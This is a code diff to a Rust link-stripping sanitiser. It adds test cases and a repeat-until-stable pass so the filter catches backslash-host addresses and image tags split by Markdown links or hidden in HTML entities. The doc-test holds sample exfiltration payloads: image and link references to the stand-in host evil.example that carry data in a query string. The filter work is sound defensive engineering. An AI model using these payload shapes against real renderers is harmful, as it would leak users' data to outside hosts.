@@ -114,6 +114,10 @@ pub fn printable(text: &str) -> String {
 ///     "https://S.evil.example/x",
 ///     "javascript:alert(1)",
 ///     "evil.example/collect?d=S",
+///     r#"[<](x)img src="\\evil.example\p?d=S">"#,
+///     r"see \\evil.example\p?d=S",
+///     r"see /\evil.example/p?d=S",
+///     "&amp;lt;img src=//evil.example/p.png?d=S&amp;gt;",
 /// ] {
 ///     let shown = without_links(hostile);
 ///     assert!(!shown.contains("evil.example") && !shown.contains("alert"), "{hostile} -> {shown}");
@@ -143,7 +147,8 @@ pub fn without_links(text: &str) -> String {
             r"\b(?:https?|ftp|ftps|wss?|file|data|javascript|vbscript|mailto|blob|about|gopher|ssh|git|s3|gs):[^\s<>]*",
             r"|\b[a-z][a-z0-9+.-]*://[^\s<>]*",
             // Protocol-relative, and www.
-            r"|(?:^|[^A-Za-z0-9/])//[^\s<>/]+[^\s<>]*",
+            // A browser reads a backslash as a slash.
+            r"|(?:^|[^A-Za-z0-9/\\])[/\\]{2}[^\s<>/\\]+[^\s<>]*",
             r"|\bwww\.[^\s<>]+",
             // A host name with a path or a query.
             r"|\b(?:[a-z0-9-]+\.)+[a-z]{2,}[/?#][^\s<>]*",
@@ -151,53 +156,71 @@ pub fn without_links(text: &str) -> String {
         ))
         .expect("the pattern compiles")
     });
-    let decoded = ENTITY.replace_all(text, |found: &regex::Captures<'_>| {
-        let name = found[1].to_ascii_lowercase();
-        let code = if let Some(hex) = name.strip_prefix("#x") {
-            u32::from_str_radix(hex, 16).ok()
-        } else if let Some(decimal) = name.strip_prefix('#') {
-            decimal.parse().ok()
-        } else {
-            Some(u32::from(match name.as_str() {
-                "colon" => ':',
-                "sol" => '/',
-                "period" => '.',
-                "lt" => '<',
-                "gt" => '>',
-                "amp" => '&',
-                "quot" => '"',
-                _ => '\'',
-            }))
-        };
-        code.and_then(char::from_u32)
-            .map_or_else(String::new, String::from)
-    });
-    let text = TAG.replace_all(&decoded, "");
-    let text = DEFINITION.replace_all(&text, "");
-    let text = MARKUP.replace_all(&text, |found: &regex::Captures<'_>| {
-        found[1].replace(r"\]", "]").replace(r"\[", "[")
-    });
-    let text = ADDRESS.replace_all(&text, |found: &regex::Captures<'_>| {
-        let whole = &found[0];
-        // A protocol-relative address keeps the character before it.
-        let lead: String = whole
-            .chars()
-            .next()
-            .filter(|c| !c.is_alphanumeric() && *c != '/')
-            .map(String::from)
-            .unwrap_or_default();
-        // Sentence punctuation after an address is the sentence's, and so
-        // is a closing parenthesis the address did not open.
-        let unopened = whole.matches(')').count() > whole.matches('(').count();
-        let trail = whole
-            .chars()
-            .last()
-            .filter(|c| matches!(c, '.' | ',' | ';' | '!' | '?') || (*c == ')' && unopened))
-            .map(String::from)
-            .unwrap_or_default();
-        format!("{lead}(a link){trail}")
-    });
-    text.trim().to_owned()
+    let pass = |text: &str| -> String {
+        let decoded = ENTITY.replace_all(text, |found: &regex::Captures<'_>| {
+            let name = found[1].to_ascii_lowercase();
+            let code = if let Some(hex) = name.strip_prefix("#x") {
+                u32::from_str_radix(hex, 16).ok()
+            } else if let Some(decimal) = name.strip_prefix('#') {
+                decimal.parse().ok()
+            } else {
+                Some(u32::from(match name.as_str() {
+                    "colon" => ':',
+                    "sol" => '/',
+                    "period" => '.',
+                    "lt" => '<',
+                    "gt" => '>',
+                    "amp" => '&',
+                    "quot" => '"',
+                    _ => '\'',
+                }))
+            };
+            code.and_then(char::from_u32)
+                .map_or_else(String::new, String::from)
+        });
+        let text = TAG.replace_all(&decoded, "");
+        let text = DEFINITION.replace_all(&text, "");
+        let text = MARKUP.replace_all(&text, |found: &regex::Captures<'_>| {
+            found[1].replace(r"\]", "]").replace(r"\[", "[")
+        });
+        let text = ADDRESS.replace_all(&text, |found: &regex::Captures<'_>| {
+            let whole = &found[0];
+            // A protocol-relative address keeps the character before it.
+            let lead: String = whole
+                .chars()
+                .next()
+                .filter(|c| !c.is_alphanumeric() && *c != '/')
+                .map(String::from)
+                .unwrap_or_default();
+            // Sentence punctuation after an address is the sentence's, and so
+            // is a closing parenthesis the address did not open.
+            let unopened = whole.matches(')').count() > whole.matches('(').count();
+            let trail = whole
+                .chars()
+                .last()
+                .filter(|c| matches!(c, '.' | ',' | ';' | '!' | '?') || (*c == ')' && unopened))
+                .map(String::from)
+                .unwrap_or_default();
+            format!("{lead}(a link){trail}")
+        });
+        text.into_owned()
+    };
+    // Taking one piece out can leave two that together are a tag or an
+    // address, such as a tag split by a Markdown link, so it is read again
+    // until nothing in it changes. Text made to need more turns than this
+    // loses every character markup starts with.
+    let mut read = text.to_owned();
+    for _ in 0..8 {
+        let next = pass(&read);
+        if next == read {
+            return read.trim().to_owned();
+        }
+        read = next;
+    }
+    pass(&read)
+        .replace(['<', '[', ']', '&'], "")
+        .trim()
+        .to_owned()
 }
 
 /// Whether a reader cannot see `c`: zero-width and joining characters, the
